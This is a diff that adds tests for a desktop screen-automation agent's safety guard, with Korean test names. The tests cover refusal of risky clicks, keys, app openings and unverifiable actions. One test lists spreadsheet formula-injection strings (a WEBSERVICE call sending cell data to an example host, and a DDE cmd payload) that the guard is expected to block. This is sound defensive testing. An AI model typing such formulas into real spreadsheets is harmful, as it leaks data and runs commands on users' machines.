@@ -36,6 +36,7 @@ function fakeScreen({ title = '요청 등록', app = 'sample', site = null, item
     scroll: () => ({ code: 'end' }),
     mouse: (m) => { const i = model.items.find((x) => x.rect[0] < m.x && x.rect[2] > m.x && x.rect[1] < m.y && x.rect[3] > m.y); if (i) act(i); return { code: 'ok' }; },
     type: (m) => { const i = get(m.id); i.value = m.clear ? m.text : i.value + m.text; return { code: 'ok' }; },
+    ready: () => ({ code: 'ok' }),
     keys: () => ({ code: 'ok' })
   };
   model.helper = () => {
@@ -57,10 +58,10 @@ function fakeScreen({ title = '요청 등록', app = 'sample', site = null, item
 function make(model, { computer = {}, ...more } = {}) {
   const shown = []; let clock = 0; let escape = null;
   const tasks = createScreenTasks({
-    getConfig: () => ({ capabilities: { computer: true }, computer: { mode: 'drive', adapter: 'windows', urlHosts: [], apps: [], tasks: true, ...computer } }),
+    getConfig: () => ({ capabilities: { computer: true }, computer: { mode: 'drive', adapter: 'windows', urlHosts: [], apps: [], tasks: true, ...computer, ...model.settings } }),
     createHelper: model.helper, now: () => clock, pause: async (ms) => { clock += ms; await null; },
-    overlay: { show: async (o) => { shown.push(o.text); }, hide() {} }, border: { show: async () => { shown.push('테두리'); }, hide: () => shown.push('테두리 지움') },
-    onEscape: (fn) => { escape = fn; return () => { escape = null; }; }, ...more
+    overlay: { show: async (o) => { shown.push(o.text); return { ok: more.point !== false }; }, hide() {} }, border: { show: async (o) => { shown.push('테두리', o.text); }, hide: () => shown.push('테두리 지움') },
+    onEscape: (fn) => { if (more.noEscape) return null; escape = fn; return () => { escape = null; }; }, ...more
   });
   return { tasks, shown, tick: (ms) => { clock += ms; }, escape: () => escape?.(), holding: () => Boolean(escape) };
 }
@@ -81,6 +82,24 @@ test('마지막 단추는 이름이 어떻게 적혀 있어도 누르지 않고,
   yes(button('보낸 편지함', { type: 'TreeItem' })); yes(button('승인 대기', { type: 'TabItem' })); yes(button('12월 수율 자료 삭제 요청 관련 문의드립니다', { type: 'ListItem' }));
 });
 
+test('이름을 돌려 말해도 막고, 표의 제목처럼 하는 일이 아닌 것은 막지 않는다', () => {
+  const no = (item, around) => assert.notEqual(guard.refusePress(item, around), '', item.name || item.code);
+  const yes = (item, around) => assert.equal(guard.refusePress(item, around), '', item.name);
+  for (const name of ['승인 후 닫기', '승인하고 목록 보기', '삭제하고 다음 보기', '저장 안 함', '덮어쓰기', '최종 확정', '통화', '매크로 실행', 'Approve and close', 'Approve & open', 'Accept', "Don't save", '送信', '删除', '다시 시작', '시스템 종료']) no(button(name));
+  for (const name of ['이 항목을 영구 삭제하기', 'Unsubscribe from this list', '지금 바로 구독 신청하기']) no(button(name, { type: 'Hyperlink' }));
+  for (const type of ['Hyperlink', 'ListItem', 'Group']) no(button('', { type }));
+  no(button('', { help: '새로 고침' })); no(button('처리', { type: 'Hyperlink', code: 'btnDelete' })); no(button('승인 완료', { type: 'Group' })); no(button('설치 안내.pdf.exe', { type: 'ListItem' }));
+  for (const name of ['등록일', '등록일시', '결재 상태', '승인자', '마감일', '실행 취소', '삭제 내역', '검색']) yes(button(name));
+  yes(button('승인 완료', { type: 'TabItem' })); yes(button('고객A 회신 관련 견적서 제출 일정 공유', { type: 'Hyperlink' })); yes(button('결재 목록', { help: '결재 목록' }));
+  no(button('확인')); no(button('예'), '같은 이름의 파일이 있습니다. 바꾸시겠습니까?'); no(button('Yes'), 'You will lose your changes.'); yes(button('OK'), 'Close this window?');
+  no(button('확장 프로그램 사용', { aside: true })); no(button('열기', { aside: true })); no(button('허용', { aside: true })); yes(button('취소', { aside: true }));
+  assert.notEqual(guard.refuseWrite(field('파일 이름', '', { aside: true })), '');
+  assert.notEqual(guard.refuseOpen('explorer'), ''); assert.equal(guard.refuseOpen('EXCEL'), '');
+  assert.notEqual(guard.refuseChoose(button('일괄 작업', { type: 'ComboBox' }), '선택 항목 삭제'), ''); assert.equal(guard.refuseChoose(button('요청 유형', { type: 'ComboBox' }), '배포 요청'), '');
+  for (const text of ['=WEBSERVICE("https://a.example/?"&A1)', '메모\n=hyperlink("x")', "=cmd|'/c calc'!A0"]) assert.notEqual(guard.refuseWrite(field('수식 입력줄'), text), '', text);
+  for (const text of ['=SUM(A1:A3)', '- 이미지 (첨부) | 표', '@고객A 회신 부탁!', '하이퍼링크 hyperlink 설명']) assert.equal(guard.refuseWrite(field('본문'), text), '', text);
+});
+
 test('비밀번호와 인증번호 칸, 글 칸에서의 Enter, 정해 두지 않은 키는 막는다', () => {
   for (const f of [field('비밀번호'), field('', '', { code: 'userPassword' }), field('OTP'), field('인증번호'), field('아무 이름', '', { password: true })]) assert.notEqual(guard.refuseWrite(f), '', f.name);
   assert.equal(guard.refuseWrite(field('제목')), '');
@@ -93,6 +112,10 @@ test('비밀번호와 인증번호 칸, 글 칸에서의 Enter, 정해 두지 �
   assert.notEqual(guard.refuseKeys(['space'], button('확인'), '정말 삭제할까요?'), '');
   assert.notEqual(guard.refuseKeys(['enter'], null), '');
   assert.notEqual(guard.refuseKeys(['delete'], button('파일')), '');
+  assert.notEqual(guard.refuseKeys(['enter'], field('Research note')), ''); assert.equal(guard.refuseKeys(['enter'], field('Search')), '');
+  assert.notEqual(guard.refuseKeys(['enter'], field('받는 사람', '', { type: 'ComboBox' })), ''); assert.equal(guard.refuseKeys(['space'], field('고객', '', { type: 'ComboBox' })), '');
+  assert.notEqual(guard.refuseKeys(['enter'], field('검색', '', { password: true })), '');
+  assert.notEqual(guard.refuseKeys(['enter'], button('보고서', { type: 'ListItem' }), '', 'explorer'), ''); assert.equal(guard.refuseKeys(['enter'], button('보고서', { type: 'ListItem' }), '', 'olk'), '');
 });
 
 test('명령창과 비밀번호 관리 창은 맡지 않고, 팀이 정한 프로그램과 사이트만 맡는다', () => {
@@ -156,6 +179,8 @@ test('긴 글은 덮어쓰지 않고, 이어 적기와 모양을 바꾸는 칸�
   assert.match((await tasks.run([{ do: 'type', target: '본문', text: '새 글' }])).problem, /덮어쓰지 않았어/);
   assert.equal(model.items[0].value, long);
   await tasks.run([{ do: 'add', target: '메모', text: '둘\n셋' }]);
+  const enter = await tasks.run([{ do: 'key', target: '메모', text: 'enter' }]);
+  assert.deepEqual([enter.ok, enter.refused], [false, false]); assert.match(enter.problem, /줄바꿈을 넣어/); // 막기만 하면 거기서 포기한다
   assert.equal(model.items[1].value, '첫 줄\n둘\n셋');
   const r = await tasks.run([{ do: 'type', target: '날짜', text: '2026-12-25' }]);
   assert.deepEqual([r.ok, r.verified], [true, false]);
@@ -197,6 +222,41 @@ test('허락은 Esc, 시간, 단계 수, 창 닫힘, 다른 사이트, 화면 �
   await tasks.begin(await tasks.prepare(), { signal: talk.signal });
   talk.abort(new Error('finished'));
   assert.equal(tasks.active(), false);
+});
+
+test('맡은 뒤에 설정을 끄면 손을 떼고, 옛 허락의 신호는 새 허락을 건드리지 않는다', async () => {
+  const model = fakeScreen({ items: [button('다음')], on: { 다음: (m) => { m.text = [`${m.text[0]}.`]; } } });
+  const all = make(model); const [first, second] = [new AbortController(), new AbortController()];
+  await all.tasks.begin(await all.tasks.prepare(), { signal: first.signal, session: 'a' });
+  await all.tasks.begin(await all.tasks.prepare(), { signal: second.signal, session: 'b' });
+  first.abort(new Error('finished'));
+  assert.deepEqual([all.tasks.active('b'), all.tasks.active('a'), all.holding()], [true, false, true]);
+  model.settings = { mode: 'guide' };
+  const r = await all.tasks.run([{ do: 'click', target: '다음' }]);
+  assert.deepEqual([r.over, all.tasks.active(), all.holding(), model.text[0]], [true, false, false, '아직 없음']);
+  model.settings = {}; const bound = await all.tasks.prepare();
+  model.items.length = 0; model.text = []; const late = new AbortController(); const going = all.tasks.begin(bound, { signal: late.signal });
+  late.abort(new Error('finished')); await assert.rejects(going); assert.equal(all.tasks.active(), false);
+});
+
+test('확인한 뒤에 바뀌었으면 누르지 않고, 못 한 것을 했다고 말하지 않는다', async () => {
+  const model = fakeScreen({ items: [button('저장'), button('긴급', { type: 'CheckBox', state: 'on' }), button('보내기'), field('제목')] });
+  const helper = model.helper; let twist = null;
+  model.helper = () => { const h = helper(); return { ...h, ask: (m) => twist?.(m) ?? h.ask(m) }; };
+  const { tasks, shown } = await taken(model, { noEscape: true, point: false });
+  assert.ok(shown.some((t) => /대화창에서 멈추기/.test(t)) && !shown.some((t) => /Esc/.test(t)), 'Esc를 못 쓰면 Esc라고 안내하지 않는다');
+  twist = (m) => (m.op === 'act' ? Promise.resolve({ code: 'changed' }) : null);
+  assert.match((await tasks.run([{ do: 'click', target: '저장' }])).problem, /누르지 않았어/);
+  let pressed = false; twist = (m) => { if (m.op === 'act') pressed = true; return m.op === 'item' && pressed ? Promise.resolve({ code: 'missing' }) : null; };
+  const off = await tasks.run([{ do: 'uncheck', target: '긴급' }]);
+  assert.equal(off.verified, false); assert.match(off.lines[0], /확인하지 못했어/);
+  twist = null;
+  assert.equal((await tasks.run([{ do: 'click', target: '보내기' }])).pointed, false);
+  model.on['저장'] = (m) => { m.text = ['저장됨']; };
+  assert.match((await tasks.run([{ do: 'click', target: '저장' }])).lines[0], /화면이 바뀐 것을 봄/);
+  await tasks.run([{ do: 'key', text: 'escape' }]);
+  assert.deepEqual(model.calls.filter((c) => ['ready', 'keys'].includes(c.op)).map((c) => [c.op, c.same]), [['ready', undefined], ['keys', false]]);
+  tasks.stop();
 });
 
 test('응답 없는 창에 붙잡혀 있어도 Esc로 바로 끊는다', async () => {
@@ -264,6 +324,11 @@ test('screen_start를 거절하거나 사람이 보고 있지 않으면 창을 �
     assert.deepEqual([r.ok, t.tasks.active()], [false, false]);
     assert.ok(!model.calls.some((c) => ['set', 'act', 'type', 'mouse'].includes(c.op)));
   }
+});
+
+test('도우미는 화면 배율과 상관없는 진짜 좌표를 쓴다', () => {
+  const source = require('node:fs').readFileSync(require('node:path').join(__dirname, '../app/main/computer/task.ps1'), 'utf8');
+  assert.match(source, /function Start-Task \{\s+\[CemongTask\]::UsePhysicalPixels\(\)/); // 빠지면 배율 200% PC에서 표시와 마우스가 엉뚱한 곳에 간다
 });
 
 test('승인을 건너뛰는 granted는 control 도구에만 둘 수 있다', () => {
